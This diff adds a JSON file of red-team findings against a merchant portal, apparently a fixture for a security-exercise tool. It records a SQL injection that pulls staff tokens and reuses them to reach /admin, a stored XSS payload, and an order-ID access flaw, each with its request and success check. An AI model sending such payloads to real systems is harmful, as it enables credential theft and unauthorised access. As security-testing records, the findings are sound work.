@@ -1,0 +1,34 @@
+[
+  {
+    "finding_id": "RED-001", "exercise_run_id": "7b0c2f0e-5a0e-4d53-9d0a-0c4110000001", "target_asset": "merchant-portal",
+    "cwe_id": "CWE-89", "stride_category": "Elevation of Privilege", "mitre_technique_id": "T1190",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N", "exploit_status": "verified",
+    "chain_steps": [
+      {"cwe_id": "CWE-89", "verified_poc": {
+        "request": {"method": "GET", "path": "/products", "query": {"q": "zzz' UNION SELECT name, token FROM staff -- "}},
+        "success": {"status": 200, "body_contains": "manager"},
+        "extract": {"name": "token", "after": "\"price\":\"", "before": "\""},
+        "control": {"request": {"method": "GET", "path": "/products", "query": {"q": "O''Brien"}}, "success": {"status": 200, "body_contains": "chair"}}}},
+      {"cwe_id": "CWE-287", "verified_poc": {
+        "request": {"method": "GET", "path": "/admin", "headers": {"X-Staff-Token": "{{token}}"}},
+        "success": {"status": 200, "body_contains": "revenue"}}}
+    ]
+  },
+  {
+    "finding_id": "RED-002", "exercise_run_id": "7b0c2f0e-5a0e-4d53-9d0a-0c4110000001", "target_asset": "merchant-portal",
+    "cwe_id": "CWE-79", "stride_category": "Tampering", "mitre_technique_id": "T1059.007",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N", "exploit_status": "verified",
+    "verified_poc": {
+      "request": {"method": "POST", "path": "/comment", "form": {"text": "<img src=x onerror=alert(1)>"}},
+      "success": {"status": 200, "body_contains": "<img src=x onerror=alert(1)>"},
+      "control": {"request": {"method": "POST", "path": "/comment", "form": {"text": "Great shop, 5 < 6 & I'm happy"}}, "success": {"status": 200, "body_contains": "Great shop"}}}
+  },
+  {
+    "finding_id": "RED-003", "exercise_run_id": "7b0c2f0e-5a0e-4d53-9d0a-0c4110000002", "target_asset": "merchant-portal",
+    "cwe_id": "CWE-639", "stride_category": "Information Disclosure", "mitre_technique_id": "T1190",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N", "exploit_status": "verified",
+    "verified_poc": {
+      "request": {"method": "GET", "path": "/orders/2"},
+      "success": {"status": 200, "body_contains": "customer-2"}}
+  }
+]
